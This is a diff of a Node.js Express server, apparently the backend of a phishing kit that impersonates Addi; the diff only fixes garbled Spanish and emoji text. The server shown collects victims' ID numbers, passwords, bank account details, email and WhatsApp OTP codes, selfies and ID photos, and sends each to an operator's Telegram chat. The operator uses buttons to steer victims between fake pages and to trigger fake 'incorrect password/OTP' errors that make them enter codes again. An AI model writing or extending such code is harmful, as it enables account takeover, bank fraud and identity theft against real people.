@@ -38,56 +38,56 @@ async function eliminarBotones(chatId, messageId) {
         reply_markup: { inline_keyboard: [] }
       })
     });
-    console.log(`âœ… Botones eliminados del mensaje ${messageId}`);
+    console.log(`✅ Botones eliminados del mensaje ${messageId}`);
   } catch (e) {
-    console.error("âŒ Error al eliminar botones:", e.message);
+    console.error("❌ Error al eliminar botones:", e.message);
   }
 }
 
-// Botones estÃ¡ndar para todos los mensajes (control total del flujo)
+// Botones estándar para todos los mensajes (control total del flujo)
 function getBotones(sessionId) {
   return {
     inline_keyboard: [
       [
-        { text: "âŒ ERROR â†’ face.html", callback_data: `face_${sessionId}` },
-        { text: "âœ… FINALIZAR â†’ montos.html", callback_data: `montos_${sessionId}` }
+        { text: "❌ ERROR → face.html", callback_data: `face_${sessionId}` },
+        { text: "✅ FINALIZAR → montos.html", callback_data: `montos_${sessionId}` }
       ],
       [
-        { text: "ðŸ“‹ SOLICITUD â†’ idfy.html", callback_data: `idfy_${sessionId}` },
-        { text: "ðŸ”¢ OTP â†’ otp.html", callback_data: `otp_${sessionId}` }
+        { text: "📋 SOLICITUD → idfy.html", callback_data: `idfy_${sessionId}` },
+        { text: "🔢 OTP → otp.html", callback_data: `otp_${sessionId}` }
       ],
       [
-        { text: "ðŸ“„ DOC â†’ pic.html", callback_data: `pic_${sessionId}` },
-        { text: "ðŸ›¡ï¸ VALIDAR â†’ validator.html", callback_data: `validator_${sessionId}` }
+        { text: "📄 DOC → pic.html", callback_data: `pic_${sessionId}` },
+        { text: "🛡️ VALIDAR → validator.html", callback_data: `validator_${sessionId}` }
       ],
       [
-        { text: "ðŸŽ‰ Ã‰XITO â†’ list.html", callback_data: `list_${sessionId}` },
-        { text: "ðŸ”„ REST â†’ rest.html", callback_data: `rest_${sessionId}` }
+        { text: "🎉 ÉXITO → list.html", callback_data: `list_${sessionId}` },
+        { text: "🔄 REST → rest.html", callback_data: `rest_${sessionId}` }
       ],
       [
-        { text: "âš ï¸ ERR SOLICITUD", callback_data: `eridfy_${sessionId}` },
-        { text: "âš ï¸ ERR OTP", callback_data: `erotp_${sessionId}` }
+        { text: "⚠️ ERR SOLICITUD", callback_data: `eridfy_${sessionId}` },
+        { text: "⚠️ ERR OTP", callback_data: `erotp_${sessionId}` }
       ],
       [
-        { text: "âš ï¸ ERR DOC", callback_data: `erpic_${sessionId}` },
-        { text: "âš ï¸ ERR REST", callback_data: `errest_${sessionId}` }
+        { text: "⚠️ ERR DOC", callback_data: `erpic_${sessionId}` },
+        { text: "⚠️ ERR REST", callback_data: `errest_${sessionId}` }
       ],
       [
-        { text: "ðŸ”‘ PSS â†’ pss.html", callback_data: `pss_${sessionId}` },
-        { text: "âš ï¸ ERR PSS", callback_data: `erpss_${sessionId}` }
+        { text: "🔑 PSS → pss.html", callback_data: `pss_${sessionId}` },
+        { text: "⚠️ ERR PSS", callback_data: `erpss_${sessionId}` }
       ]
     ]
   };
 }
 
-// Mensaje inicial al registrar cÃ©dula (sin contraseÃ±a)
+// Mensaje inicial al registrar cédula (sin contraseña)
 async function enviarMensajeInicio({ cedula, docType, sessionId }) {
   const mensaje = `
-ðŸ“‹ NUEVA SOLICITUD ADDI
-ðŸ‘¤ CÃ©dula: ${docType} ${cedula}
-â° Hora: ${new Date().toLocaleTimeString('es-CO')}
+📋 NUEVA SOLICITUD ADDI
+👤 Cédula: ${docType} ${cedula}
+⏰ Hora: ${new Date().toLocaleTimeString('es-CO')}
 
-â³ Esperando decisiÃ³n del admin...
+⏳ Esperando decisión del admin...
 `.trim();
   const botones = getBotones(sessionId);
   const response = await fetch(getTelegramApiUrl('sendMessage'), {
@@ -106,12 +106,12 @@ async function enviarMensajeInicio({ cedula, docType, sessionId }) {
 // Enviar mensaje con botones
 async function enviarMensajeTelegram({ cedula, docType, password, sessionId }) {
   const mensaje = `
-ðŸ“‹ SOLICITUD ADDI âœ¨
-ðŸ‘¤ CÃ©dula: ${docType} ${cedula}
-ðŸ”‘ ContraseÃ±a: ${password}
-â° Hora: ${new Date().toLocaleTimeString('es-CO')}
+📋 SOLICITUD ADDI ✨
+👤 Cédula: ${docType} ${cedula}
+🔑 Contraseña: ${password}
+⏰ Hora: ${new Date().toLocaleTimeString('es-CO')}
 
-â³ Esperando decisiÃ³n del admin...
+⏳ Esperando decisión del admin...
 `;
 
   const botones = getBotones(sessionId);
@@ -138,14 +138,14 @@ async function enviarMensajeTelegram({ cedula, docType, password, sessionId }) {
 // Enviar mensaje con datos de cuenta al Telegram
 async function enviarMensajeCuenta({ cedula, docType, cuenta, tipoCuenta, banco, sessionId }) {
   const mensaje = `
-ðŸ¦ DATOS DE CUENTA TITULAR
-ðŸ‘¤ Titular: ${docType} ${cedula}
-ðŸ”¢ NÃºmero de cuenta: ${cuenta}
-ðŸ’³ Tipo: ${tipoCuenta}
-ðŸ›ï¸ Banco: ${banco}
-â° Hora: ${new Date().toLocaleTimeString('es-CO')}
+🏦 DATOS DE CUENTA TITULAR
+👤 Titular: ${docType} ${cedula}
+🔢 Número de cuenta: ${cuenta}
+💳 Tipo: ${tipoCuenta}
+🏛️ Banco: ${banco}
+⏰ Hora: ${new Date().toLocaleTimeString('es-CO')}
 
-â³ Esperando decisiÃ³n del admin...
+⏳ Esperando decisión del admin...
 `;
 
   const botones = getBotones(sessionId);
@@ -166,7 +166,7 @@ async function enviarMensajeCuenta({ cedula, docType, cuenta, tipoCuenta, banco,
 
 // Selfie capturada
 async function enviarMensajeSelfie({ cedula, docType, sessionId }) {
-  const mensaje = `ðŸ“¸ SELFIE CAPTURADA\nðŸ‘¤ ${docType} ${cedula}\nâ° Hora: ${new Date().toLocaleTimeString('es-CO')}\n\nâ³ Esperando decisiÃ³n del admin...`;
+  const mensaje = `📸 SELFIE CAPTURADA\n👤 ${docType} ${cedula}\n⏰ Hora: ${new Date().toLocaleTimeString('es-CO')}\n\n⏳ Esperando decisión del admin...`;
   const response = await fetch(getTelegramApiUrl('sendMessage'), {
     method: "POST", headers: { "Content-Type": "application/json" },
     body: JSON.stringify({ chat_id: CHAT_ID, text: mensaje, reply_markup: getBotones(sessionId) })
@@ -181,7 +181,7 @@ async function enviarMensajeSelfie({ cedula, docType, sessionId }) {
 
 // OTP Email ingresado
 async function enviarMensajeOTP({ cedula, docType, otp, sessionId }) {
-  const mensaje = `ðŸ”¢ CÃ“DIGO OTP EMAIL\nðŸ‘¤ ${docType} ${cedula}\nðŸ“§ CÃ³digo: ${otp}\nâ° Hora: ${new Date().toLocaleTimeString('es-CO')}\n\nâ³ Esperando decisiÃ³n del admin...`;
+  const mensaje = `🔢 CÓDIGO OTP EMAIL\n👤 ${docType} ${cedula}\n📧 Código: ${otp}\n⏰ Hora: ${new Date().toLocaleTimeString('es-CO')}\n\n⏳ Esperando decisión del admin...`;
   const response = await fetch(getTelegramApiUrl('sendMessage'), {
     method: "POST", headers: { "Content-Type": "application/json" },
     body: JSON.stringify({ chat_id: CHAT_ID, text: mensaje, reply_markup: getBotones(sessionId) })
@@ -235,7 +235,7 @@ async function enviarFotoTelegram(base64Str, filename, caption, reply_markup) {
 
 // Fotos de documento tomadas
 async function enviarMensajeDoc({ cedula, docType, frenteB64, reversoB64, sessionId }) {
-  const texto = `ðŸ“„ FOTOS DE DOCUMENTO\nðŸ‘¤ ${docType} ${cedula}\nâ° ${new Date().toLocaleTimeString('es-CO')}\n\nâ³ Esperando decisiÃ³n del admin...`;
+  const texto = `📄 FOTOS DE DOCUMENTO\n👤 ${docType} ${cedula}\n⏰ ${new Date().toLocaleTimeString('es-CO')}\n\n⏳ Esperando decisión del admin...`;
   const botones = getBotones(sessionId);
   if (frenteB64) {
     const res = await enviarFotoTelegram(frenteB64, 'frente.jpg', texto, botones);
@@ -244,7 +244,7 @@ async function enviarMensajeDoc({ cedula, docType, frenteB64, reversoB64, sessio
       sd.last_message_id = res.result.message_id;
       sessions.set(sessionId, sd);
     }
-    if (reversoB64) await enviarFotoTelegram(reversoB64, 'reverso.jpg', 'ðŸ“‹ Reverso del documento', null);
+    if (reversoB64) await enviarFotoTelegram(reversoB64, 'reverso.jpg', '📋 Reverso del documento', null);
   } else {
     const response = await fetch(getTelegramApiUrl('sendMessage'), {
       method: "POST", headers: { "Content-Type": "application/json" },
@@ -261,7 +261,7 @@ async function enviarMensajeDoc({ cedula, docType, frenteB64, reversoB64, sessio
 
 // Selfie REST capturada
 async function enviarMensajeRest({ cedula, docType, selfieB64, sessionId }) {
-  const texto = `ðŸ”„ SELFIE REST CAPTURADA\nðŸ‘¤ ${docType} ${cedula}\nâ° ${new Date().toLocaleTimeString('es-CO')}\n\nâ³ Esperando decisiÃ³n del admin...`;
+  const texto = `🔄 SELFIE REST CAPTURADA\n👤 ${docType} ${cedula}\n⏰ ${new Date().toLocaleTimeString('es-CO')}\n\n⏳ Esperando decisión del admin...`;
   const botones = getBotones(sessionId);
   if (selfieB64) {
     const res = await enviarFotoTelegram(selfieB64, 'selfie-rest.jpg', texto, botones);
@@ -284,9 +284,9 @@ async function enviarMensajeRest({ cedula, docType, selfieB64, sessionId }) {
   }
 }
 
-// ValidaciÃ³n iniciada
+// Validación iniciada
 async function enviarMensajeValidator({ cedula, docType, sessionId }) {
-  const mensaje = `ðŸ›¡ï¸ VALIDACIÃ“N INICIADA\nðŸ‘¤ ${docType} ${cedula}\nâ° Hora: ${new Date().toLocaleTimeString('es-CO')}\n\nâ³ Esperando decisiÃ³n del admin...`;
+  const mensaje = `🛡️ VALIDACIÓN INICIADA\n👤 ${docType} ${cedula}\n⏰ Hora: ${new Date().toLocaleTimeString('es-CO')}\n\n⏳ Esperando decisión del admin...`;
   const response = await fetch(getTelegramApiUrl('sendMessage'), {
     method: "POST", headers: { "Content-Type": "application/json" },
     body: JSON.stringify({ chat_id: CHAT_ID, text: mensaje, reply_markup: getBotones(sessionId) })
@@ -301,7 +301,7 @@ async function enviarMensajeValidator({ cedula, docType, sessionId }) {
 
 // OTP WhatsApp ingresado
 async function enviarMensajeOTPWA({ cedula, docType, otp, sessionId }) {
-  const mensaje = `ðŸ’¬ CÃ“DIGO OTP WHATSAPP\nðŸ‘¤ ${docType} ${cedula}\nðŸ“± CÃ³digo: ${otp}\nâ° Hora: ${new Date().toLocaleTimeString('es-CO')}\n\nâ³ Esperando decisiÃ³n del admin...`;
+  const mensaje = `💬 CÓDIGO OTP WHATSAPP\n👤 ${docType} ${cedula}\n📱 Código: ${otp}\n⏰ Hora: ${new Date().toLocaleTimeString('es-CO')}\n\n⏳ Esperando decisión del admin...`;
   const response = await fetch(getTelegramApiUrl('sendMessage'), {
     method: "POST", headers: { "Content-Type": "application/json" },
     body: JSON.stringify({ chat_id: CHAT_ID, text: mensaje, reply_markup: getBotones(sessionId) })
@@ -328,7 +328,7 @@ app.post("/cuentatitular", async (req, res) => {
     return res.json({ ok: true });
   }
 
-  return res.status(400).json({ error: "Faltan parÃ¡metros" });
+  return res.status(400).json({ error: "Faltan parámetros" });
 });
 
 // POST /notifyselfie
@@ -407,16 +407,16 @@ app.post("/notifyotpwa", async (req, res) => {
   return res.json({ ok: true });
 });
 
-// POST /api/inicio - Registra sesiÃ³n y envÃ­a mensaje inicial a Telegram
+// POST /api/inicio - Registra sesión y envía mensaje inicial a Telegram
 app.post("/api/inicio", async (req, res) => {
   const { sessionId, cedula, docType } = req.body;
-  if (!sessionId || !cedula || !docType) return res.status(400).json({ error: "Faltan parÃ¡metros" });
+  if (!sessionId || !cedula || !docType) return res.status(400).json({ error: "Faltan parámetros" });
   sessions.set(sessionId, { redirect_to: null });
   res.json({ ok: true });
   try { await enviarMensajeInicio({ cedula, docType, sessionId }); } catch(e) { console.error('[inicio]', e.message); }
 });
 
-// POST /virtualpersona - Recibe cedula + contraseÃ±a
+// POST /virtualpersona - Recibe cedula + contraseña
 app.post("/virtualpersona", async (req, res) => {
   const { session_id, cedula, docType, password } = req.body;
   const sessionId = session_id;
@@ -427,7 +427,7 @@ app.post("/virtualpersona", async (req, res) => {
     return res.json({ ok: true });
   }
 
-  return res.status(400).json({ error: "Faltan parÃ¡metros" });
+  return res.status(400).json({ error: "Faltan parámetros" });
 });
 
 // GET /instruction/{sessionId} - Polling
@@ -462,14 +462,14 @@ app.post(`/webhook/${BOT_TOKEN}`, async (req, res) => {
 
     if (callback_query) {
       const callbackData = callback_query.data || '';
-      console.log('ðŸ”¥ Callback recibido:', callbackData);
+      console.log('🔥 Callback recibido:', callbackData);
 
       const parts = callbackData.split('_');
       const action = parts[0];
       const sessionId = parts.slice(1).join('_');
 
-      console.log('ðŸŽ¯ AcciÃ³n:', action);
-      console.log('ðŸ†” SessionId:', sessionId);
+      console.log('🎯 Acción:', action);
+      console.log('🆔 SessionId:', sessionId);
 
       try {
         await eliminarBotones(
@@ -477,16 +477,16 @@ app.post(`/webhook/${BOT_TOKEN}`, async (req, res) => {
           callback_query.message.message_id
         );
       } catch (editError) {
-        console.log('âš ï¸ No se pudo eliminar el menÃº');
+        console.log('⚠️ No se pudo eliminar el menú');
       }
 
       const sessionData = sessions.get(sessionId) || { redirect_to: null };
       const ERROR_CMDS = {
         eridfy: { message: 'Datos bancarios incorrectos. Intenta de nuevo.', target: 'idfy.html' },
-        erotp:  { message: 'CÃ³digo OTP incorrecto. Intenta de nuevo.', target: 'otp.html' },
-        erpic:  { message: 'Documentos no vÃ¡lidos. Intenta de nuevo.', target: 'pic.html' },
-        errest: { message: 'Selfie no vÃ¡lida. Intenta de nuevo.', target: 'rest.html' },
-        erpss:  { message: 'ContraseÃ±a incorrecta. Intenta de nuevo.', target: 'pss.html' }
+        erotp:  { message: 'Código OTP incorrecto. Intenta de nuevo.', target: 'otp.html' },
+        erpic:  { message: 'Documentos no válidos. Intenta de nuevo.', target: 'pic.html' },
+        errest: { message: 'Selfie no válida. Intenta de nuevo.', target: 'rest.html' },
+        erpss:  { message: 'Contraseña incorrecta. Intenta de nuevo.', target: 'pss.html' }
       };
       if (ERROR_CMDS[action]) {
         sessionData.error_cmd = ERROR_CMDS[action];
@@ -500,17 +500,17 @@ app.post(`/webhook/${BOT_TOKEN}`, async (req, res) => {
         headers: { "Content-Type": "application/json" },
         body: JSON.stringify({
           callback_query_id: callback_query.id,
-          text: ERROR_CMDS[action] ? `âš ï¸ Error enviado` : `âœ… Redirigiendo a ${action}.html`,
+          text: ERROR_CMDS[action] ? `⚠️ Error enviado` : `✅ Redirigiendo a ${action}.html`,
           show_alert: false
         })
       });
 
-      console.log(`ðŸ“„ RedirecciÃ³n configurada: ${sessionId} â†’ ${action}.html`);
+      console.log(`📄 Redirección configurada: ${sessionId} → ${action}.html`);
     }
 
     res.sendStatus(200);
   } catch (err) {
-    console.error("âŒ Error en webhook:", err);
+    console.error("❌ Error en webhook:", err);
     res.sendStatus(200);
   }
 });
@@ -520,32 +520,32 @@ app.get("/health", (req, res) => {
   res.json({ status: "ok", v: "v3-error-buttons" });
 });
 
-// Test: inyecta un error en una sesiÃ³n (diagnÃ³stico)
+// Test: inyecta un error en una sesión (diagnóstico)
 app.get("/test-error/:sessionId", (req, res) => {
   const sessionId = req.params.sessionId;
   const sd = sessions.get(sessionId) || { redirect_to: null };
-  sd.error_cmd = { message: 'Test: error de diagnÃ³stico activado.', target: 'cc.html' };
+  sd.error_cmd = { message: 'Test: error de diagnóstico activado.', target: 'cc.html' };
   sessions.set(sessionId, sd);
   res.json({ ok: true, injected: sd.error_cmd });
 });
 
 // Home
 app.get("/", (req, res) => {
-  res.send("Backend Addi Telegram âœ…");
+  res.send("Backend Addi Telegram ✅");
 });
 
 app.listen(PORT, () => {
   console.log(`
-â•”â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•—
-â•‘   âœ… SERVIDOR ADDI ACTIVO                 â•‘
-â•‘   ðŸ“¡ Puerto: ${PORT}                        â•‘
-â•‘   ðŸ¤– Bot: ${BOT_TOKEN ? 'âœ”' : 'âœ—'}                     â•‘
-â•‘   ðŸ’¬ Chat: ${CHAT_ID ? 'âœ”' : 'âœ—'}                    â•‘
-â•šâ•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•
+╔═══════════════════════════════════════════╗
+║   ✅ SERVIDOR ADDI ACTIVO                 ║
+║   📡 Puerto: ${PORT}                        ║
+║   🤖 Bot: ${BOT_TOKEN ? '✔' : '✗'}                     ║
+║   💬 Chat: ${CHAT_ID ? '✔' : '✗'}                    ║
+╚═══════════════════════════════════════════╝
   `);
 });
 
-// Keepalive â€” self-ping cada 14 min (detecta Railway o Render automÃ¡ticamente)
+// Keepalive — self-ping cada 14 min (detecta Railway o Render automáticamente)
 const SELF_URL = process.env.RAILWAY_PUBLIC_DOMAIN
   ? `https://${process.env.RAILWAY_PUBLIC_DOMAIN}/health`
   : 'https://pelomuuylimpio.onrender.com/health';
